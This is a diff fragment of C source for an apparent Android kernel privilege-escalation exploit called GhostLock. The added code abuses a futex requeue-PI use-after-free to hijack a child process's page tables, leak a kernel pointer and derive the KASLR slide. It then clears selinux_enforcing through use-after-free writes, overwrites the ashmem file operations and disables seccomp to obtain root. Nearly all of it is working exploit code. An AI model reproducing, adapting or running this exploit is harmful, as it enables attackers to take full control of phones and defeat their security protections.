+    if (fcntl(dp[1], F_SETFL, fl & ~O_NONBLOCK) < 0) {
+        bad("pipe restore failed, errno %d", errno);
+        return 0;
+    }
+    info("pipe filled with %zu bytes", filler);
+
+    memset(ks_state, 0, KS_PAGE);
+    g_ks_keepalive = 1;
+    pid_t b = fork();
+    if (b == 0) {
+        /* Do not keep the adb shell pty open after this child blocks forever
+         * inside write() with the fake PGD. */
+        int dn = open("/dev/null", O_RDWR);
+        if (dn >= 0) {
+            dup2(dn, 0);
+            dup2(dn, 1);
+            dup2(dn, 2);
+            if (dn > 2)
+                close(dn);
+        }
+        ks_find_collisions_child();
+        g_ks_keepalive = 0;
+        ptrace(PTRACE_TRACEME, 0, 0, 0);
+        raise(SIGSTOP);
+        /* Stay blocked inside write() after leaking the first bytes.
+         * Returning to userspace with the fake PGD would fault and exit_mmap()
+         * could then free the fake page-table page.  A blocking write larger
+         * than the pipe capacity copies one pipe-full chunk (including the
+         * 8-byte leak) and then sleeps in the kernel forever. */
+        for (;;) {
+            ssize_t r = write(dp[1], (const void *)0x81331240ull, 0x100000u);
+            if (r < 0 && errno == EINTR)
+                continue;
+            usleep(1000);
+        }
+    }
+    if (b < 0) {
+        g_ks_keepalive = 0;
+        bad("fork live leak child failed, errno %d", errno);
+        return 0;
+    }
+    g_live_child_pid = b;
+    g_ks_keepalive = 0;
+    while (!__atomic_load_n(&ks_state->done, __ATOMIC_ACQUIRE))
+        usleep(1000);
+    gl_word b_mm = ks_solve_mm();
+    if (!b_mm) {
+        bad("live child mm leak failed");
+        kill_live_child(b);
+        return 0;
+    }
+    good("live child %d mm 0x%llx", (int)b, GL_A(b_mm));
+
+    int st = 0;
+    if (waitpid(b, &st, 0) < 0 || !WIFSTOPPED(st)) {
+        bad("live child did not stop, status 0x%x", st);
+        kill_live_child(b);
+        return 0;
+    }
+    if (ptrace(PTRACE_CONT, b, 0, 0) < 0) {
+        bad("ptrace continue failed, errno %d", errno);
+        kill_live_child(b);
+        return 0;
+    }
+    usleep(200000);
+
+    g_pgd_target = b_mm + 0x48; /* mm->pgd */
+    make_pgd_write_payload(page_base, g_pgd_target);
+    g_pgd_active = 1;
+    g_leak_mode = 0;
+    stamp_fill(STAMP_LEN, STAMP_NICE_A);
+
+    pthread_t w, o, c;
+    pthread_create(&w, NULL, waiter_fn, NULL);
+    pthread_create(&o, NULL, owner_fn, NULL);
+    pthread_create(&c, NULL, consumer_fn, NULL);
+    while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started))
+        usleep(1000);
+    usleep(200000);
+    errno = 0;
+    syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
+    if (errno != EDEADLK)
+        bad("cmp_requeue_pi returned errno %d, wanted EDEADLK", errno);
+    unsigned waited = 0;
+    while (!atomic_load(&consumer_done) && waited < STAMP_WAIT_MS) {
+        usleep(1000);
+        waited++;
+    }
+    if (!atomic_load(&consumer_done)) {
+        bad("pi chain walk is spinning");
+        kill_live_child(b);
+        return 0;
+    }
+    g_pgd_active = 0;
+    if (g_stamp_hit < 0) {
+        bad("pgd write did not land");
+        kill_live_child(b);
+        return 0;
+    }
+    good("pgd overwritten, stamp offset %d", g_stamp_offset);
+
+    size_t left = filler;
+    while (left) {
+        size_t want = left > sizeof(fillbuf) ? sizeof(fillbuf) : left;
+        ssize_t n = read(dp[0], fillbuf, want);
+        if (n <= 0) {
+            bad("pipe drain failed, errno %d", errno);
+            return 0;
+        }
+        left -= (size_t)n;
+    }
+    struct pollfd pfd;
+    pfd.fd = dp[0];
+    pfd.events = POLLIN;
+    pfd.revents = 0;
+    int pr = poll(&pfd, 1, 3000);
+    if (pr <= 0) {
+        bad("live child did not write the leak, poll %d", pr);
+        return 0;
+    }
+    uint64_t val = 0;
+    ssize_t got = read(dp[0], &val, 8);
+    if (got != 8) {
+        bad("leak read got %zd, errno %d", got, errno);
+        return 0;
+    }
+    uint64_t anchor = 0xffffff8008b52d00ull; /* ashmem_ioctl link */
+    if (val < 0xffffff8000000000ull || val >= 0xfffffffffffff000ull) {
+        bad("leaked value 0x%llx is not a kernel pointer", GL_A(val));
+        return 0;
+    }
+    uint64_t slide = val - anchor;
+    if ((slide & 0xfffull) != 0 || slide > 0x2000000000ull) {
+        bad("leaked value 0x%llx gives an invalid slide 0x%llx", GL_A(val), GL_A(slide));
+        return 0;
+    }
+    g_pgd_slide = slide;
+    good("kaslr slide 0x%llx (ashmem_ioctl runtime 0x%llx)", GL_A(slide), GL_A(val));
+    return 1;
+}
+
 int main(int argc, char **argv) {
     if (argc >= 1 && gl_shell_invoked_as_su(argv[0]))
         return root_su(argc, argv);
@@ -1867,6 +2614,9 @@ int main(int argc, char **argv) {
     setvbuf(stderr, NULL, _IONBF, 0);
     int no_shell = 0;
     int check_only = 0;
+    int leak_only = 0;
+    int kbase_only = 0;
+    int apatch = 0;
     int want_menu = 0;
     if (argc == 2 && !strcmp(argv[1], "--menu")) {
         int opened = root_menu();
@@ -1885,6 +2635,23 @@ int main(int argc, char **argv) {
             }
             if (!strcmp(argv[i], "--check")) {
                 check_only = 1;
+                continue;
+            }
+            if (!strcmp(argv[i], "--leak-only")) {
+                leak_only = 1;
+                continue;
+            }
+            if (!strcmp(argv[i], "--kbase")) {
+                kbase_only = 1;
+                continue;
+            }
+            if (!strcmp(argv[i], "--apatch")) {
+                apatch = 1;
+                continue;
+            }
+            if (!strcmp(argv[i], "--slide") && i + 1 < argc) {
+                g_forced_slide = strtoull(argv[++i], 0, 0);
+                g_has_forced_slide = 1;
                 continue;
             }
             usage(argv[0]);
@@ -1907,6 +2674,10 @@ int main(int argc, char **argv) {
         return 64;
     }
     gl_profile_print(&g_profile, &runtime);
+    g_dmap_mode = g_profile.exploit.dmap_leak ? 1 : 0;
+    g_task_seccomp_off = g_profile.layout.task_seccomp_off;
+    if (g_profile.layout.mm_obj_size)
+        g_mm_obj_size = g_profile.layout.mm_obj_size;
     if (check_only) {
 #if STAMP_SWEEP_METHODS
         report_perf_access();
@@ -1914,8 +2685,127 @@ int main(int argc, char **argv) {
         return 0;
     }
 
+    if (kbase_only) {
+        if (leak_only) {
+            if (!run_kbase_stage())
+                return 2;
+            g_forced_slide = g_pgd_slide;
+            g_has_forced_slide = 1;
+        } else {
+            /* One-shot: run the KASLR stage in a child that stays alive with
+             * its threads/pgd-hijacked child, then re-exec ourselves with the
+             * leaked slide so the root stage starts from a completely clean
+             * process image. */
+            uint64_t slide = 0;
+            uint64_t b_child = 0;
+            int have_result = 0;
+            pid_t child = -1;
+            for (int attempt = 1; attempt <= 3; attempt++) {
+                int pfd[2];
+                if (pipe(pfd)) {
+                    bad("oneshot pipe failed, errno %d", errno);
+                    return 2;
+                }
+                child = fork();
+                if (child < 0) {
+                    bad("oneshot fork failed, errno %d", errno);
+                    close(pfd[0]);
+                    close(pfd[1]);
+                    return 2;
+                }
+                if (child == 0) {
+                    close(pfd[0]);
+                    int ok = run_kbase_stage();
+                    if (ok) {
+                        uint64_t msg[2] = {g_pgd_slide, (uint64_t)(uint32_t)g_live_child_pid};
+                        ssize_t n = write(pfd[1], msg, sizeof(msg));
+                        (void)n;
+                    }
+                    close(pfd[1]);
+                    if (!ok)
+                        _exit(1);
+                    int dn = open("/dev/null", O_RDWR);
+                    if (dn >= 0) {
+                        dup2(dn, 0);
+                        dup2(dn, 1);
+                        dup2(dn, 2);
+                        if (dn > 2)
+                            close(dn);
+                    }
+                    for (;;)
+                        pause();
+                    _exit(0);
+                }
+                close(pfd[1]);
+                uint64_t msg[2] = {0, 0};
+                size_t got_total = 0;
+                while (got_total < sizeof(msg)) {
+                    ssize_t r = read(pfd[0], (char *)msg + got_total, sizeof(msg) - got_total);
+                    if (r < 0 && errno == EINTR)
+                        continue;
+                    if (r <= 0)
+                        break;
+                    got_total += (size_t)r;
+                }
+                close(pfd[0]);
+                if (got_total == sizeof(msg)) {
+                    slide = msg[0];
+                    b_child = msg[1];
+                    have_result = 1;
+                    break;
+                }
+                int wst = 0;
+                while (waitpid(child, &wst, 0) < 0 && errno == EINTR) {
+                }
+                child = -1;
+                slide = 0;
+                b_child = 0;
+                if (attempt < 3) {
+                    bad("oneshot kbase attempt %d failed, retrying", attempt);
+                    sleep(1);
+                }
+            }
+            if (!have_result || child <= 0) {
+                bad("oneshot kbase child did not return a slide after 3 attempts");
+                return 2;
+            }
+            char child_pid_str[32];
+            snprintf(child_pid_str, sizeof(child_pid_str), "%d", (int)child);
+            setenv("GHOSTLOCK_KBASE_CHILD", child_pid_str, 1);
+            if (b_child > 1) {
+                char b_pid_str[32];
+                snprintf(b_pid_str, sizeof(b_pid_str), "%llu",
+                         (unsigned long long)b_child);
+                setenv("GHOSTLOCK_KBASE_B_CHILD", b_pid_str, 1);
+            }
+            char slide_str[32];
+            snprintf(slide_str, sizeof(slide_str), "0x%llx", (unsigned long long)slide);
+            char *new_argv[64];
+            int n = 0;
+            new_argv[n++] = argv[0];
+            new_argv[n++] = "--slide";
+            new_argv[n++] = slide_str;
+            for (int i = 1; i < argc && n < 62; i++) {
+                if (!strcmp(argv[i], "--kbase"))
+                    continue;
+                new_argv[n++] = argv[i];
+            }
+            new_argv[n] = NULL;
+            execv("/proc/self/exe", new_argv);
+            bad("oneshot execv failed, errno %d", errno);
+            return 2;
+        }
+    }
     if (!relocate_profile_for_kaslr())
         return 2;
+    if (leak_only) {
+        good("kaslr slide 0x%llx",
+             (unsigned long long)(g_profile.addr.kernel_image_base - 0xffffff8008080000ull));
+        if (kbase_only)
+            for (;;)
+                sleep(3600);
+        return 0;
+    }
 
     if (!strcmp(g_profile.exploit.path, "tty-ldisc-callgadget-v1")) {
         if (g_profile.layout.mm_obj_size)
@@ -1928,6 +2818,10 @@ int main(int argc, char **argv) {
         return gl_ldisc_root(&runtime, no_shell, want_menu);
     }
 
+    /* One-shot kbase runs in an isolated child process, so this process is
+     * clean here. Keep stage 0 futex words and reset synchronization state. */
+    g_futex_stage = 0;
+    reset_stage_state();
     if (!prepare_stack_stamp()) {
 #if STAMP_SWEEP_METHODS
         if (!g_stamp_exhausted)
@@ -1948,30 +2842,32 @@ int main(int argc, char **argv) {
         bad("cannot prepare a writable kernel page");
         return 2;
     }
+
+    /* When running in an app domain, /dev/ashmem is SELinux-denied until we
+     * clear selinux_enforcing. Do that with four one-byte UAF writes (the
+     * parent pointer value has a zero low byte), then open /dev/ashmem. */
+    errno = 0;
+    int pre_ashmem = open("/dev/ashmem", O_RDWR | O_CLOEXEC);
+    if (pre_ashmem >= 0) {
+        close(pre_ashmem);
+    } else if (errno == EACCES) {
+        info("cannot open /dev/ashmem before fops patch (errno %d); clearing selinux_enforcing", errno);
+        for (unsigned i = 0; i < RECLAIM_WRITE_SLOT_COUNT; i++) {
+            if (!perform_preset_write(g_last_page_base, SELINUX_ENFORCING + i, i)) {
+                bad("failed to clear selinux_enforcing");
+                return 2;
+            }
+        }
+        good("selinux_enforcing cleared via UAF writes");
+    } else {
+        info("pre-open /dev/ashmem errno %d, continuing", errno);
+    }
+
+    g_futex_stage = 5;
+    reset_stage_state();
     make_reclaimed_write_payload(ASHMEM_MISC_FOPS);
     stamp_fill(STAMP_LEN, STAMP_NICE_A);
-
-    pthread_t w, o, c;
-    pthread_create(&w, NULL, waiter_fn, NULL);
-    pthread_create(&o, NULL, owner_fn, NULL);
-    pthread_create(&c, NULL, consumer_fn, NULL);
-    while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started))
-        usleep(1000);
-    usleep(200000);
-    errno = 0;
-    syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
-    if (errno != EDEADLK)
-        bad("cmp_requeue_pi returned errno %d, wanted %d", errno, EDEADLK);
-    unsigned waited = 0;
-    while (!atomic_load(&consumer_done) && waited < STAMP_WAIT_MS) {
-        usleep(1000);
-        waited++;
-    }
-    if (!atomic_load(&consumer_done)) {
-        bad("pi chain walk is spinning, reboot the device");
-        return 6;
-    }
-    int hit = g_stamp_hit;
+    int hit = run_stamp_cycle();
     if (hit < 0)
         hit = find_fake_fops_word(STAMP_FOPS_WITNESS, ASHMEM_MISC_FOPS);
     if (hit < 0) {
@@ -2024,5 +2920,25 @@ int main(int argc, char **argv) {
     if (getuid() != 0 || geteuid() != 0)
         return 3;
 
-    return gl_finish_root(&runtime, no_shell, want_menu);
+    if (g_task_seccomp_off && !disable_current_seccomp(afd, current_task))
+        bad("could not clear seccomp for current task");
+
+    protect_kbase_tree();
+    root_kbase_tree(afd);
+
+    int apatch_ok = 1;
+    if (apatch)
+        apatch_ok = setup_apatch();
+
+    if (apatch) {
+        int restored = restore_ashmem_misc_fops(afd);
+        if (restored)
+            return apatch_ok ? 0 : 7;
+        bad("ashmem fops restore failed; holding the reclaim with GhostLock daemon");
+    }
+
+    int finish_rc = gl_finish_root(&runtime, no_shell, want_menu);
+    if (apatch && !apatch_ok)
+        return 7;
+    return finish_rc;
 }
